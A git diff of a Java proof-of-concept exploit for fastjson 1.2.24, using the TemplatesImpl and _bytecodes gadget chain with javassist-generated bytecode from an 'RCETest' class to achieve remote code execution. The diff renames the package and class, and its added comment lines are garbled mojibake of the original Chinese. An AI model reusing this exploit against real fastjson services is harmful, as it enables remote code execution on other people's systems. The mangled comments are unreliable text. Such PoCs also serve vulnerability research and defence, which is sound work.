@@ -1,4 +1,4 @@
-package com.nk7.demo.templates;
+package com.nk7.v1224;
 
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
@@ -8,12 +8,12 @@ import javassist.ClassPool;
 import java.util.Base64;
 
 /**
- * 博客「TemplatesImpl + _bytecodes」链；需 Feature.SupportNonPublicField。
- * 仅建议在 fastjson 1.2.24 附近版本配合 -Pfv-124 使用。
+ * 鍗氬銆孴emplatesImpl + _bytecodes銆嶉摼锛涢渶 Feature.SupportNonPublicField銆?
+ * 浠呭缓璁湪 fastjson 1.2.24 闄勮繎鐗堟湰閰嶅悎 -Pfv-124 浣跨敤銆?
  * <p>
  * mvn -q exec:java -Dexec.mainClass=com.wuya.demo.templates.TemplatesPoc124 -Pfv-124
  */
-public class TemplatesPoc124 {
+public class Fastjson1224TemplatesPoc {
 
     public static void main(String[] args) throws Exception {
         byte[] code = ClassPool.getDefault().get(RCETest.class.getName()).toBytecode();
@@ -34,3 +34,4 @@ public class TemplatesPoc124 {
                 + "}";
     }
 }
+
